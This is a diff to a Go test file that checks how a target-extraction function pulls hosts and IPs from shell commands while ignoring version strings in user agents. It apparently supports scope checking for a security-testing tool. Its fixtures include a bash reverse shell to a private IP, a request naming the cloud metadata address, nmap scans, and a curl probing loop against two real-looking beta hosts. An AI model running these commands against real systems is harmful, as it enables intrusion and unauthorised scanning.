@@ -500,3 +500,53 @@ func TestExtractTargetsIgnoresShellVariables(t *testing.T) {
 		}
 	}
 }
+
+func TestExtractTargetsIgnoresUserAgentVersionsButKeepsRealIPs(t *testing.T) {
+	cases := []struct {
+		name string
+		cmd  string
+		want []string
+	}{
+		{
+			"chrome user-agent in curl command",
+			`cd /opt/blade/data/tasks/2/i1539 && UA="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36" && for u in "https://betatestingtools.argaam.com/content/updatemenu" "https://betatesting.argaam.com/ar/content/updatemenu"; do echo "=== $u"; curl -s -k -m 40 -o "p_$(echo $u | md5sum | cut -c1-8).html" -w "status=%{http_code} bytes=%{size_download} time=%{time_total}\n" -A "$UA" "$u"; sleep 1.6; done`,
+			[]string{"betatestingtools.argaam.com", "betatesting.argaam.com"},
+		},
+		{
+			"other browser and oid versions ignored",
+			`curl -A "Edg/121.0.2277.83 CriOS/120.0.6099.119 Dalvik/2.1.0.0 OpenSSL/3.0.11.0" "https://api.example.com/v1" && echo 1.3.6.1.4.1`,
+			[]string{"api.example.com"},
+		},
+		{
+			"percent-encoded user-agent ignored",
+			`curl "https://api.example.com/q?ua=Chrome%2F120.0.0.0"`,
+			[]string{"api.example.com"},
+		},
+		{
+			"real bare ip and cidr still extracted",
+			`nmap 120.0.0.0 && nmap 120.0.0.0/24`,
+			[]string{"120.0.0.0", "120.0.0.0/24"},
+		},
+		{
+			"dev tcp reverse shell ip still extracted",
+			`bash -c 'bash -i >& /dev/tcp/10.0.0.5/4444 0>&1'`,
+			[]string{"10.0.0.5"},
+		},
+		{
+			"ip inside url path or with port still extracted",
+			`curl http://example.com/proxy/10.0.0.5 && curl fake/10.0.0.5:8080 && curl -A "http://169.254.169.254/" https://api.example.com/`,
+			[]string{"example.com", "169.254.169.254", "api.example.com", "10.0.0.5"},
+		},
+	}
+	for _, tc := range cases {
+		got := ExtractTargets(tc.cmd)
+		if len(got) != len(tc.want) {
+			t.Fatalf("%s: got %v want %v", tc.name, got, tc.want)
+		}
+		for i := range got {
+			if got[i] != tc.want[i] {
+				t.Fatalf("%s: got %v want %v", tc.name, got, tc.want)
+			}
+		}
+	}
+}
